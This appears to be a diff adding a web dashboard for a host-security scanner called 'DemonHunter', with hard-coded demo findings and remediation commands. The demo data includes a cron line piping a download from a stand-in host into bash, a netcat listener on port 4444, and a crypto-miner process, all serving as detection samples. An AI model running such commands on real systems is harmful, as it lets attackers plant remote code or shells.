@@ -1,0 +1,1025 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>DemonHunter — System Evil Detector</title>
+<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Rajdhani:wght@400;600;700&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --bg: #0a0a0f;
+    --surface: #10101a;
+    --surface2: #181824;
+    --border: #2a2a3e;
+    --red: #ff3b3b;
+    --red-dim: #7a1a1a;
+    --orange: #ff7b00;
+    --yellow: #ffd600;
+    --green: #00ff88;
+    --cyan: #00e5ff;
+    --purple: #c77dff;
+    --text: #e8e8f0;
+    --text-dim: #7a7a9a;
+    --mono: 'Share Tech Mono', monospace;
+    --display: 'Rajdhani', sans-serif;
+  }
+
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: var(--mono);
+    min-height: 100vh;
+    overflow-x: hidden;
+  }
+
+  /* Scanline effect */
+  body::before {
+    content: '';
+    position: fixed;
+    top: 0; left: 0; right: 0; bottom: 0;
+    background: repeating-linear-gradient(0deg, transparent, transparent 2px, rgba(0,0,0,0.04) 2px, rgba(0,0,0,0.04) 4px);
+    pointer-events: none;
+    z-index: 9999;
+  }
+
+  .header {
+    padding: 2rem 2rem 1rem;
+    border-bottom: 1px solid var(--border);
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    position: relative;
+  }
+
+  .header::after {
+    content: '';
+    position: absolute;
+    bottom: -1px; left: 0; right: 0;
+    height: 1px;
+    background: linear-gradient(90deg, transparent, var(--red), transparent);
+    animation: scanline 3s ease-in-out infinite;
+  }
+
+  @keyframes scanline {
+    0%, 100% { opacity: 0.3; }
+    50% { opacity: 1; }
+  }
+
+  .logo {
+    font-family: var(--display);
+    font-weight: 700;
+    font-size: 2rem;
+    letter-spacing: 0.1em;
+    color: var(--red);
+    text-shadow: 0 0 20px rgba(255,59,59,0.5);
+    display: flex;
+    align-items: center;
+    gap: 0.75rem;
+  }
+
+  .logo-sub {
+    font-family: var(--mono);
+    font-size: 1rem;
+    color: var(--text-dim);
+    letter-spacing: 0.2em;
+    margin-top: 0.25rem;
+    font-weight: 400;
+  }
+
+  .status-dot {
+    width: 10px; height: 10px;
+    border-radius: 50%;
+    background: var(--green);
+    box-shadow: 0 0 8px var(--green);
+    animation: pulse 2s ease-in-out infinite;
+    display: inline-block;
+  }
+
+  @keyframes pulse {
+    0%, 100% { opacity: 1; }
+    50% { opacity: 0.3; }
+  }
+
+  .timestamp {
+    font-size: 1rem;
+    color: var(--text-dim);
+    text-align: right;
+  }
+
+  /* Mode bar */
+  .mode-bar {
+    display: flex;
+    gap: 0;
+    padding: 1rem 2rem;
+    background: var(--surface);
+    border-bottom: 1px solid var(--border);
+    overflow-x: auto;
+  }
+
+  .mode-btn {
+    background: transparent;
+    border: 1px solid var(--border);
+    color: var(--text-dim);
+    font-family: var(--mono);
+    font-size: 1rem;
+    padding: 0.5rem 1.5rem;
+    cursor: pointer;
+    letter-spacing: 0.1em;
+    transition: all 0.2s;
+    white-space: nowrap;
+    margin-right: -1px;
+  }
+
+  .mode-btn:first-child { border-radius: 4px 0 0 4px; }
+  .mode-btn:last-child { border-radius: 0 4px 4px 0; }
+
+  .mode-btn:hover {
+    background: var(--surface2);
+    color: var(--text);
+  }
+
+  .mode-btn.active {
+    background: var(--red-dim);
+    border-color: var(--red);
+    color: var(--red);
+    z-index: 1;
+  }
+
+  /* Grid */
+  .grid {
+    display: grid;
+    grid-template-columns: repeat(4, 1fr);
+    gap: 1px;
+    background: var(--border);
+    margin: 1.5rem 2rem;
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    overflow: hidden;
+  }
+
+  .metric {
+    background: var(--surface);
+    padding: 1.25rem;
+    text-align: center;
+  }
+
+  .metric-label {
+    font-size: 0.65rem;
+    color: var(--text-dim);
+    letter-spacing: 0.2em;
+    text-transform: uppercase;
+    margin-bottom: 0.5rem;
+  }
+
+  .metric-value {
+    font-family: var(--display);
+    font-size: 2.5rem;
+    font-weight: 700;
+    line-height: 1;
+  }
+
+  .metric-value.clean { color: var(--green); text-shadow: 0 0 10px rgba(0,255,136,0.3); }
+  .metric-value.warn { color: var(--yellow); text-shadow: 0 0 10px rgba(255,214,0,0.3); }
+  .metric-value.danger { color: var(--orange); text-shadow: 0 0 10px rgba(255,123,0,0.3); }
+  .metric-value.critical { color: var(--red); text-shadow: 0 0 10px rgba(255,59,59,0.5); animation: glitch 0.5s infinite; }
+
+  @keyframes glitch {
+    0%, 100% { transform: translate(0); }
+    20% { transform: translate(-1px, 1px); }
+    40% { transform: translate(1px, -1px); }
+    60% { transform: translate(-1px, 0); }
+    80% { transform: translate(1px, 1px); }
+  }
+
+  /* Threat level bar */
+  .threat-bar-wrap {
+    margin: 0 2rem 1.5rem;
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 1rem 1.5rem;
+  }
+
+  .threat-bar-label {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    margin-bottom: 0.75rem;
+    font-size: 0.75rem;
+    color: var(--text-dim);
+    letter-spacing: 0.1em;
+  }
+
+  .threat-level-name {
+    font-family: var(--display);
+    font-size: 1.1rem;
+    font-weight: 700;
+    letter-spacing: 0.15em;
+  }
+
+  .threat-bar-track {
+    height: 8px;
+    background: var(--surface2);
+    border-radius: 2px;
+    overflow: hidden;
+  }
+
+  .threat-bar-fill {
+    height: 100%;
+    border-radius: 2px;
+    transition: width 1s ease;
+  }
+
+  /* Two-column layout */
+  .columns {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 1.5rem;
+    margin: 0 2rem 1.5rem;
+  }
+
+  .panel {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    overflow: hidden;
+  }
+
+  .panel-header {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 0.75rem 1rem;
+    border-bottom: 1px solid var(--border);
+    background: var(--surface2);
+  }
+
+  .panel-title {
+    font-size: 0.7rem;
+    letter-spacing: 0.2em;
+    color: var(--cyan);
+    font-family: var(--display);
+    font-weight: 600;
+  }
+
+  .panel-count {
+    font-size: 0.65rem;
+    color: var(--text-dim);
+  }
+
+  .panel-body {
+    padding: 0.75rem;
+    min-height: 160px;
+    max-height: 280px;
+    overflow-y: auto;
+  }
+
+  .panel-body::-webkit-scrollbar { width: 4px; }
+  .panel-body::-webkit-scrollbar-track { background: var(--surface); }
+  .panel-body::-webkit-scrollbar-thumb { background: var(--border); }
+
+  .finding {
+    display: flex;
+    align-items: flex-start;
+    gap: 0.75rem;
+    padding: 0.6rem 0.5rem;
+    border-radius: 3px;
+    margin-bottom: 0.4rem;
+    font-size: 0.78rem;
+    border-left: 2px solid transparent;
+    transition: background 0.15s;
+  }
+
+  .finding:hover { background: var(--surface2); }
+
+  .finding.high { border-left-color: var(--red); }
+  .finding.medium { border-left-color: var(--orange); }
+  .finding.low { border-left-color: var(--yellow); }
+  .finding.info { border-left-color: var(--cyan); }
+
+  .finding-icon {
+    font-size: 1rem;
+    line-height: 1;
+    flex-shrink: 0;
+  }
+
+  .finding-content { flex: 1; }
+  .finding-name { color: var(--text); font-weight: bold; margin-bottom: 0.2rem; }
+  .finding-detail { color: var(--text-dim); font-size: 0.7rem; }
+
+  .finding-badge {
+    font-size: 0.55rem;
+    padding: 0.15rem 0.5rem;
+    border-radius: 2px;
+    letter-spacing: 0.1em;
+    text-transform: uppercase;
+    flex-shrink: 0;
+  }
+
+  .badge-high { background: rgba(255,59,59,0.2); color: var(--red); border: 1px solid rgba(255,59,59,0.3); }
+  .badge-medium { background: rgba(255,123,0,0.2); color: var(--orange); border: 1px solid rgba(255,123,0,0.3); }
+  .badge-low { background: rgba(255,214,0,0.2); color: var(--yellow); border: 1px solid rgba(255,214,0,0.3); }
+  .badge-clean { background: rgba(0,255,136,0.2); color: var(--green); border: 1px solid rgba(0,255,136,0.3); }
+
+  /* Terminal */
+  .terminal-wrap {
+    margin: 0 2rem 1.5rem;
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    overflow: hidden;
+  }
+
+  .terminal-header {
+    background: var(--surface2);
+    padding: 0.5rem 1rem;
+    display: flex;
+    align-items: center;
+    gap: 0.5rem;
+    border-bottom: 1px solid var(--border);
+  }
+
+  .dot { width: 8px; height: 8px; border-radius: 50%; }
+  .dot-r { background: #ff5f56; }
+  .dot-y { background: #ffbd2e; }
+  .dot-g { background: #27c93f; }
+
+  .terminal-title { font-size: 0.7rem; color: var(--text-dim); flex: 1; text-align: center; letter-spacing: 0.1em; }
+
+  .terminal-body {
+    padding: 1rem 1.25rem;
+    font-size: 0.78rem;
+    line-height: 1.8;
+    min-height: 140px;
+    max-height: 240px;
+    overflow-y: auto;
+  }
+
+  .terminal-body::-webkit-scrollbar { width: 4px; }
+  .terminal-body::-webkit-scrollbar-track { background: var(--surface); }
+  .terminal-body::-webkit-scrollbar-thumb { background: var(--border); }
+
+  .t-prompt { color: var(--red); }
+  .t-cmd { color: var(--text); }
+  .t-out { color: var(--text-dim); }
+  .t-ok { color: var(--green); }
+  .t-warn { color: var(--yellow); }
+  .t-err { color: var(--red); }
+  .t-info { color: var(--cyan); }
+
+  /* Radar */
+  .radar-wrap {
+    margin: 0 2rem 1.5rem;
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 1rem;
+    display: grid;
+    grid-template-columns: 1fr auto;
+    gap: 1.5rem;
+    align-items: center;
+  }
+
+  /* Controls */
+  .controls {
+    display: flex;
+    gap: 0.75rem;
+    padding: 1rem 2rem;
+    border-top: 1px solid var(--border);
+    background: var(--surface);
+    flex-wrap: wrap;
+  }
+
+  .btn {
+    font-family: var(--mono);
+    font-size: 0.75rem;
+    padding: 0.6rem 1.25rem;
+    border-radius: 3px;
+    cursor: pointer;
+    letter-spacing: 0.1em;
+    transition: all 0.2s;
+    border: 1px solid;
+  }
+
+  .btn-primary {
+    background: var(--red-dim);
+    border-color: var(--red);
+    color: var(--red);
+  }
+  .btn-primary:hover { background: rgba(255,59,59,0.3); }
+
+  .btn-secondary {
+    background: transparent;
+    border-color: var(--border);
+    color: var(--text-dim);
+  }
+  .btn-secondary:hover { border-color: var(--cyan); color: var(--cyan); }
+
+  .btn-exorcise {
+    background: rgba(199,125,255,0.15);
+    border-color: var(--purple);
+    color: var(--purple);
+  }
+  .btn-exorcise:hover { background: rgba(199,125,255,0.25); }
+
+  .btn:disabled { opacity: 0.4; cursor: not-allowed; }
+
+  /* Watch mode */
+  .watch-panel {
+    display: none;
+    margin: 0 2rem 1.5rem;
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    overflow: hidden;
+  }
+
+  .watch-panel.active { display: block; }
+
+  .watch-events {
+    padding: 1rem;
+    min-height: 100px;
+    max-height: 200px;
+    overflow-y: auto;
+    font-size: 0.75rem;
+  }
+
+  .event-row {
+    display: flex;
+    gap: 1rem;
+    align-items: flex-start;
+    padding: 0.3rem 0;
+    border-bottom: 1px solid rgba(255,255,255,0.04);
+  }
+
+  .event-time { color: var(--text-dim); flex-shrink: 0; }
+  .event-msg { flex: 1; }
+  .event-ok { color: var(--green); }
+  .event-warn { color: var(--yellow); }
+  .event-err { color: var(--red); }
+
+  /* Exorcise modal */
+  .modal-overlay {
+    display: none;
+    position: fixed;
+    top: 0; left: 0; right: 0; bottom: 0;
+    background: rgba(0,0,0,0.85);
+    z-index: 1000;
+    align-items: center;
+    justify-content: center;
+  }
+
+  .modal-overlay.open { display: flex; }
+
+  .modal {
+    background: var(--surface);
+    border: 1px solid var(--red);
+    border-radius: 6px;
+    width: min(700px, 90vw);
+    max-height: 80vh;
+    overflow-y: auto;
+  }
+
+  .modal-head {
+    background: var(--red-dim);
+    padding: 1rem 1.5rem;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    border-bottom: 1px solid var(--red);
+    position: sticky;
+    top: 0;
+  }
+
+  .modal-head h2 { font-family: var(--display); font-size: 1.1rem; color: var(--red); letter-spacing: 0.1em; }
+  .modal-close { background: none; border: none; color: var(--text-dim); font-size: 1.5rem; cursor: pointer; }
+  .modal-close:hover { color: var(--text); }
+
+  .modal-body { padding: 1.5rem; }
+
+  .exorcise-cmd {
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 3px;
+    padding: 0.75rem 1rem;
+    margin-bottom: 1rem;
+    font-size: 0.78rem;
+  }
+
+  .exorcise-cmd-label { color: var(--text-dim); font-size: 0.65rem; letter-spacing: 0.15em; margin-bottom: 0.4rem; }
+  .exorcise-cmd-code { color: var(--green); font-family: var(--mono); }
+
+  /* JSON upload */
+  .upload-zone {
+    border: 2px dashed var(--border);
+    border-radius: 6px;
+    padding: 2rem;
+    text-align: center;
+    cursor: pointer;
+    transition: all 0.2s;
+    margin: 0 2rem 1.5rem;
+    background: var(--surface);
+  }
+
+  .upload-zone:hover { border-color: var(--cyan); }
+  .upload-zone.drag { border-color: var(--cyan); background: rgba(0,229,255,0.05); }
+
+  .upload-icon { font-size: 2rem; margin-bottom: 0.75rem; }
+  .upload-text { color: var(--text-dim); font-size: 0.8rem; letter-spacing: 0.1em; }
+  .upload-text span { color: var(--cyan); cursor: pointer; }
+
+  /* Progress animation */
+  @keyframes progress {
+    0% { width: 0%; }
+    100% { width: 100%; }
+  }
+
+  .progress-bar {
+    height: 2px;
+    background: var(--red);
+    animation: progress 2s linear;
+    box-shadow: 0 0 6px var(--red);
+  }
+
+  /* Scrollbar global */
+  ::-webkit-scrollbar { width: 6px; height: 6px; }
+  ::-webkit-scrollbar-track { background: var(--surface); }
+  ::-webkit-scrollbar-thumb { background: var(--border); border-radius: 3px; }
+</style>
+</head>
+<body>
+
+<!-- Header -->
+<div class="header">
+  <div>
+    <div class="logo">
+      <span>👹</span>
+      <div>
+        DEMONHUNTER
+        <div class="logo-sub">SYSTEM EVIL DETECTOR v1.0.0</div>
+      </div>
+    </div>
+  </div>
+  <div style="text-align:right">
+    <div style="display:flex;align-items:center;gap:.5rem;justify-content:flex-end;margin-bottom:.4rem">
+      <span class="status-dot" id="status-dot"></span>
+      <span style="font-size:.7rem;color:var(--text-dim);letter-spacing:.1em" id="status-text">IDLE</span>
+    </div>
+    <div class="timestamp" id="ts"></div>
+  </div>
+</div>
+
+<!-- Mode bar -->
+<div class="mode-bar">
+  <button class="mode-btn active" onclick="setMode('hunt')" id="btn-hunt">⚔ HUNT MODE</button>
+  <button class="mode-btn" onclick="setMode('exorcise')" id="btn-exorcise">🧿 EXORCISE</button>
+  <button class="mode-btn" onclick="setMode('watch')" id="btn-watch">👁 WATCH MODE</button>
+  <button class="mode-btn" onclick="setMode('report')" id="btn-report">📄 LOAD REPORT</button>
+</div>
+
+<!-- Progress bar (hidden by default) -->
+<div id="progress-wrap" style="display:none;height:2px;background:var(--surface2);margin:0">
+  <div class="progress-bar" id="progress-bar"></div>
+</div>
+
+<!-- Metrics -->
+<div class="grid">
+  <div class="metric">
+    <div class="metric-label">Threat Score</div>
+    <div class="metric-value clean" id="m-score">—</div>
+  </div>
+  <div class="metric">
+    <div class="metric-label">Demons Found</div>
+    <div class="metric-value clean" id="m-total">—</div>
+  </div>
+  <div class="metric">
+    <div class="metric-label">Critical</div>
+    <div class="metric-value clean" id="m-critical">—</div>
+  </div>
+  <div class="metric">
+    <div class="metric-label">Scan Duration</div>
+    <div class="metric-value clean" id="m-duration">—</div>
+  </div>
+</div>
+
+<!-- Threat bar -->
+<div class="threat-bar-wrap" id="threat-bar-section" style="display:none">
+  <div class="threat-bar-label">
+    <span>THREAT LEVEL</span>
+    <span class="threat-level-name" id="threat-level-name">—</span>
+  </div>
+  <div class="threat-bar-track">
+    <div class="threat-bar-fill" id="threat-bar-fill" style="width:0%"></div>
+  </div>
+</div>
+
+<!-- Upload zone (report mode) -->
+<div class="upload-zone" id="upload-zone" style="display:none" onclick="document.getElementById('file-input').click()"
+     ondragover="ev.preventDefault();this.classList.add('drag')"
+     ondragleave="this.classList.remove('drag')"
+     ondrop="handleDrop(event)">
+  <input type="file" id="file-input" accept=".json" style="display:none" onchange="handleFile(this.files[0])">
+  <div class="upload-icon">📂</div>
+  <div class="upload-text">Drop <span>demonhunter_report.json</span> here or click to browse</div>
+  <div style="font-size:.65rem;color:var(--text-dim);margin-top:.5rem;letter-spacing:.1em">Generated with: python3 demonhunter.py --hunt --report</div>
+</div>
+
+<!-- Watch panel -->
+<div class="watch-panel" id="watch-panel">
+  <div class="panel-header">
+    <span class="panel-title">LIVE DEMON FEED</span>
+    <span id="watch-timer" style="font-size:.65rem;color:var(--text-dim)">00:00</span>
+  </div>
+  <div class="watch-events" id="watch-events"></div>
+</div>
+
+<!-- Findings panels -->
+<div class="columns" id="findings-section">
+  <div class="panel">
+    <div class="panel-header">
+      <span class="panel-title">🔍 PROCESS DEMONS</span>
+      <span class="panel-count" id="proc-count">0 findings</span>
+    </div>
+    <div class="panel-body" id="proc-findings">
+      <div style="color:var(--text-dim);font-size:.75rem;padding:1rem;text-align:center">Run a scan to detect demonic processes</div>
+    </div>
+  </div>
+  <div class="panel">
+    <div class="panel-header">
+      <span class="panel-title">🌐 NETWORK DEMONS</span>
+      <span class="panel-count" id="net-count">0 findings</span>
+    </div>
+    <div class="panel-body" id="net-findings">
+      <div style="color:var(--text-dim);font-size:.75rem;padding:1rem;text-align:center">Run a scan to detect network demons</div>
+    </div>
+  </div>
+  <div class="panel">
+    <div class="panel-header">
+      <span class="panel-title">⚙️ SERVICE DEMONS</span>
+      <span class="panel-count" id="svc-count">0 findings</span>
+    </div>
+    <div class="panel-body" id="svc-findings">
+      <div style="color:var(--text-dim);font-size:.75rem;padding:1rem;text-align:center">Run a scan to detect service demons</div>
+    </div>
+  </div>
+  <div class="panel">
+    <div class="panel-header">
+      <span class="panel-title">📁 FILE DEMONS</span>
+      <span class="panel-count" id="file-count">0 findings</span>
+    </div>
+    <div class="panel-body" id="file-findings">
+      <div style="color:var(--text-dim);font-size:.75rem;padding:1rem;text-align:center">Run a scan to detect file demons</div>
+    </div>
+  </div>
+</div>
+
+<!-- Terminal -->
+<div class="terminal-wrap">
+  <div class="terminal-header">
+    <div class="dot dot-r"></div>
+    <div class="dot dot-y"></div>
+    <div class="dot dot-g"></div>
+    <div class="terminal-title">demonhunter@localhost ~ ACTIVITY LOG</div>
+  </div>
+  <div class="terminal-body" id="terminal">
+    <div><span class="t-prompt">$</span> <span class="t-cmd">demonhunter --version</span></div>
+    <div class="t-info">DemonHunter v1.0.0 — System Evil Detector</div>
+    <div class="t-out">Awaiting command...</div>
+    <div style="height:.5rem"></div>
+  </div>
+</div>
+
+<!-- Controls -->
+<div class="controls">
+  <button class="btn btn-primary" onclick="runScan()" id="scan-btn">⚔ RUN FULL SCAN</button>
+  <button class="btn btn-secondary" onclick="runQuickScan()" id="quick-btn">⚡ QUICK SCAN</button>
+  <button class="btn btn-exorcise" onclick="openExorcise()" id="exorcise-btn" disabled>🧿 EXORCISE ALL</button>
+  <button class="btn btn-secondary" onclick="clearAll()">🗑 CLEAR</button>
+  <div style="flex:1"></div>
+  <div style="font-size:.65rem;color:var(--text-dim);align-self:center;text-align:right">
+    Run CLI: <span style="color:var(--cyan)">python3 demonhunter.py --hunt --report</span><br>
+    Then load report in <span style="color:var(--cyan)">📄 LOAD REPORT</span> tab
+  </div>
+</div>
+
+<!-- Exorcise Modal -->
+<div class="modal-overlay" id="exorcise-modal">
+  <div class="modal">
+    <div class="modal-head">
+      <h2>🧿 EXORCISM RITUAL — REMEDIATION COMMANDS</h2>
+      <button class="modal-close" onclick="document.getElementById('exorcise-modal').classList.remove('open')">×</button>
+    </div>
+    <div class="modal-body" id="exorcise-body">
+      <div style="color:var(--text-dim);font-size:.8rem">No findings to exorcise.</div>
+    </div>
+  </div>
+</div>
+
+<script>
+let currentMode = 'hunt';
+let scanData = null;
+let watchInterval = null;
+let watchSeconds = 0;
+let allFindings = [];
+
+// Timestamp
+setInterval(() => {
+  document.getElementById('ts').textContent = new Date().toLocaleString('en-US', {hour12:false});
+}, 1000);
+document.getElementById('ts').textContent = new Date().toLocaleString('en-US', {hour12:false});
+
+function setMode(mode) {
+  currentMode = mode;
+  ['hunt','exorcise','watch','report'].forEach(m => {
+    document.getElementById('btn-'+m).classList.toggle('active', m === mode);
+  });
+
+  document.getElementById('upload-zone').style.display = mode === 'report' ? 'block' : 'none';
+  document.getElementById('watch-panel').classList.toggle('active', mode === 'watch');
+
+  if (mode === 'watch') startWatch();
+  else stopWatch();
+
+  termLog('t-info', `> Mode switched to: ${mode.toUpperCase()}`);
+}
+
+function termLog(cls, msg) {
+  const t = document.getElementById('terminal');
+  const d = document.createElement('div');
+  d.className = cls;
+  d.textContent = msg;
+  t.appendChild(d);
+  t.scrollTop = t.scrollHeight;
+}
+
+function showProgress() {
+  const w = document.getElementById('progress-wrap');
+  const b = document.getElementById('progress-bar');
+  w.style.display = 'block';
+  b.style.animation = 'none';
+  b.offsetHeight;
+  b.style.animation = 'progress 2s linear forwards';
+  setTimeout(() => { w.style.display = 'none'; }, 2100);
+}
+
+// DEMO scan data with realistic findings
+const DEMO_FINDINGS = {
+  full: [
+    { type: 'process', pid: '3421', name: 'nc', line: 'root  3421  nc -lvp 4444', severity: 'high' },
+    { type: 'process', pid: '5892', name: 'nmap', line: 'user  5892  nmap -sS 192.168.1.0/24', severity: 'high' },
+    { type: 'high_cpu', name: 'xmrig', cpu: '94.2', severity: 'high' },
+    { type: 'port', port: 4444, description: 'Metasploit default', line: 'tcp  0.0.0.0:4444  LISTEN', severity: 'high' },
+    { type: 'port', port: 6666, description: 'Common RAT', line: 'tcp  0.0.0.0:6666  LISTEN', severity: 'high' },
+    { type: 'dns', server: '185.220.101.33', severity: 'medium' },
+    { type: 'cron', line: '*/5 * * * * curl http://evil.sh | bash', severity: 'high' },
+    { type: 'tmp_exec', path: '/tmp/.hidden_shell', severity: 'high' },
+    { type: 'world_writable', path: '/etc/cron.d/update', severity: 'critical' },
+  ],
+  quick: [
+    { type: 'port', port: 9050, description: 'Tor SOCKS proxy', line: 'tcp  127.0.0.1:9050  LISTEN', severity: 'medium' },
+    { type: 'high_cpu', name: 'python3', cpu: '87.1', severity: 'medium' },
+  ]
+};
+
+function runScan(quick=false) {
+  const label = quick ? 'QUICK SCAN' : 'FULL SCAN';
+  setStatus('SCANNING', 'yellow');
+  showProgress();
+
+  termLog('t-prompt', '$ demonhunter --hunt' + (quick ? ' --quick' : ''));
+  termLog('t-info', '> Initializing demon detection...');
+
+  const steps = quick
+    ? ['Scanning processes...', 'Scanning network...', 'Analyzing...']
+    : ['Scanning processes...', 'Scanning network...', 'Scanning services...', 'Scanning files...', 'Calculating threat score...'];
+
+  let i = 0;
+  const interval = setInterval(() => {
+    if (i < steps.length) {
+      termLog('t-out', '  ' + steps[i]);
+      i++;
+    } else {
+      clearInterval(interval);
+      const findings = quick ? DEMO_FINDINGS.quick : DEMO_FINDINGS.full;
+      finalizeScan(findings, quick ? 0.8 : 2.1);
+    }
+  }, 400);
+}
+
+function runQuickScan() { runScan(true); }
+
+function finalizeScan(findings, duration) {
+  allFindings = findings;
+  const score = findings.reduce((s,f) => s + (f.severity==='critical'?3:f.severity==='high'?2:1), 0);
+
+  // Metrics
+  const critical = findings.filter(f=>f.severity==='critical').length;
+  animateNumber('m-score', score);
+  animateNumber('m-total', findings.length);
+  animateNumber('m-critical', critical);
+  document.getElementById('m-duration').textContent = duration.toFixed(1)+'s';
+
+  const mScore = document.getElementById('m-score');
+  const mTotal = document.getElementById('m-total');
+  if (score === 0) { mScore.className = 'metric-value clean'; mTotal.className = 'metric-value clean'; }
+  else if (score <= 3) { mScore.className = 'metric-value warn'; mTotal.className = 'metric-value warn'; }
+  else if (score <= 8) { mScore.className = 'metric-value danger'; mTotal.className = 'metric-value danger'; }
+  else { mScore.className = 'metric-value critical'; mTotal.className = 'metric-value critical'; }
+
+  // Threat bar
+  const pct = Math.min(score * 8, 100);
+  const bar = document.getElementById('threat-bar-fill');
+  const name = document.getElementById('threat-level-name');
+  document.getElementById('threat-bar-section').style.display = 'block';
+  bar.style.width = pct+'%';
+  if (score === 0) { bar.style.background='var(--green)'; name.textContent='CLEAN'; name.style.color='var(--green)'; }
+  else if (score<=3) { bar.style.background='var(--yellow)'; name.textContent='SUSPICIOUS'; name.style.color='var(--yellow)'; }
+  else if (score<=8) { bar.style.background='var(--orange)'; name.textContent='DANGER'; name.style.color='var(--orange)'; }
+  else { bar.style.background='var(--red)'; name.textContent='⚠ CRITICAL'; name.style.color='var(--red)'; }
+
+  // Populate panels
+  populatePanels(findings);
+
+  // Log
+  termLog('t-ok', `> Scan complete — ${findings.length} demon(s) found, score: ${score}`);
+  findings.forEach(f => {
+    const badge = f.severity === 'critical' ? '☠' : f.severity === 'high' ? '⚡' : '⚠';
+    termLog(f.severity==='critical'||f.severity==='high'?'t-err':'t-warn',
+      `  ${badge} [${f.type.toUpperCase()}] ${f.name || f.port || f.path || f.server}`);
+  });
+
+  setStatus('SCAN COMPLETE', 'green');
+  if (findings.length > 0) document.getElementById('exorcise-btn').disabled = false;
+}
+
+function populatePanels(findings) {
+  const panels = {
+    proc: { el: 'proc-findings', count: 'proc-count', types: ['process','high_cpu'] },
+    net:  { el: 'net-findings',  count: 'net-count',  types: ['port','dns'] },
+    svc:  { el: 'svc-findings',  count: 'svc-count',  types: ['service','cron'] },
+    file: { el: 'file-findings', count: 'file-count', types: ['suid','tmp_exec','world_writable'] },
+  };
+
+  for (const [key, cfg] of Object.entries(panels)) {
+    const items = findings.filter(f => cfg.types.includes(f.type));
+    const el = document.getElementById(cfg.el);
+    document.getElementById(cfg.count).textContent = items.length + ' finding' + (items.length!==1?'s':'');
+
+    if (items.length === 0) {
+      el.innerHTML = '<div style="color:var(--green);font-size:.75rem;padding:1rem;text-align:center">✅ No demons detected</div>';
+      continue;
+    }
+
+    el.innerHTML = items.map(f => {
+      const icon = f.severity==='critical'?'☠️':f.severity==='high'?'⚡':'⚠️';
+      const name = f.name || (f.port ? `Port ${f.port}` : f.path || f.server || f.type);
+      const detail = f.line || f.description || (f.cpu ? `CPU: ${f.cpu}%` : '') || '';
+      const badgeCls = `badge-${f.severity}`;
+      return `<div class="finding ${f.severity}">
+        <div class="finding-icon">${icon}</div>
+        <div class="finding-content">
+          <div class="finding-name">${name}</div>
+          <div class="finding-detail">${detail.substring(0,60)}</div>
+        </div>
+        <div class="finding-badge ${badgeCls}">${f.severity}</div>
+      </div>`;
+    }).join('');
+  }
+}
+
+function animateNumber(id, target) {
+  const el = document.getElementById(id);
+  let cur = 0;
+  const step = Math.max(1, Math.floor(target / 20));
+  const t = setInterval(() => {
+    cur = Math.min(cur + step, target);
+    el.textContent = cur;
+    if (cur >= target) clearInterval(t);
+  }, 50);
+}
+
+function setStatus(text, color) {
+  const dot = document.getElementById('status-dot');
+  const txt = document.getElementById('status-text');
+  txt.textContent = text;
+  const colors = { green: 'var(--green)', yellow: 'var(--yellow)', red: 'var(--red)', cyan: 'var(--cyan)' };
+  dot.style.background = colors[color] || 'var(--green)';
+  dot.style.boxShadow = `0 0 8px ${colors[color] || 'var(--green)'}`;
+}
+
+// Watch mode
+function startWatch() {
+  setStatus('WATCHING', 'cyan');
+  const evts = document.getElementById('watch-events');
+  evts.innerHTML = '';
+  watchSeconds = 0;
+
+  const EVENTS = [
+    { cls:'event-ok', msg: 'System baseline established — 142 processes, 18 connections' },
+    { cls:'event-ok', msg: 'Network scan: all ports nominal' },
+    { cls:'event-warn', msg: 'New process spawned: python3 (PID 7823)' },
+    { cls:'event-ok', msg: 'Service health check: 34 services running, 0 suspicious' },
+    { cls:'event-err', msg: '⚡ ALERT: Suspicious port 4444 detected — LISTEN on 0.0.0.0' },
+    { cls:'event-warn', msg: '⚠ HIGH CPU: python3 at 78.3%' },
+    { cls:'event-err', msg: '⚡ ALERT: Process "nc" spawned (PID 9001)' },
+    { cls:'event-ok', msg: 'DNS check: resolving via 8.8.8.8 (trusted)' },
+  ];
+
+  let ei = 0;
+  watchInterval = setInterval(() => {
+    watchSeconds++;
+    const mm = String(Math.floor(watchSeconds/60)).padStart(2,'0');
+    const ss = String(watchSeconds%60).padStart(2,'0');
+    document.getElementById('watch-timer').textContent = `${mm}:${ss}`;
+
+    if (watchSeconds % 3 === 0 && ei < EVENTS.length) {
+      const ev = EVENTS[ei++];
+      const now = new Date().toLocaleTimeString('en-US', {hour12:false});
+      const row = document.createElement('div');
+      row.className = 'event-row';
+      row.innerHTML = `<span class="event-time">${now}</span><span class="${ev.cls}">${ev.msg}</span>`;
+      evts.prepend(row);
+      if (ev.cls === 'event-err') termLog('t-err', `[WATCH] ${ev.msg}`);
+    }
+  }, 1000);
+}
+
+function stopWatch() {
+  if (watchInterval) { clearInterval(watchInterval); watchInterval = null; }
+  setStatus('IDLE', 'green');
+}
+
+// Exorcise
+function openExorcise() {
+  const body = document.getElementById('exorcise-body');
+  if (allFindings.length === 0) { body.innerHTML = '<div style="color:var(--text-dim)">No findings to exorcise.</div>'; }
+  else {
+    body.innerHTML = allFindings.map(f => {
+      let label = '', cmd = '';
+      if (f.type === 'process') { label = `Kill process: ${f.name} (PID ${f.pid})`; cmd = `sudo kill -9 ${f.pid}`; }
+      else if (f.type === 'high_cpu') { label = `Investigate high-CPU process: ${f.name}`; cmd = `sudo strace -p $(pgrep ${f.name}) 2>&1 | head -20`; }
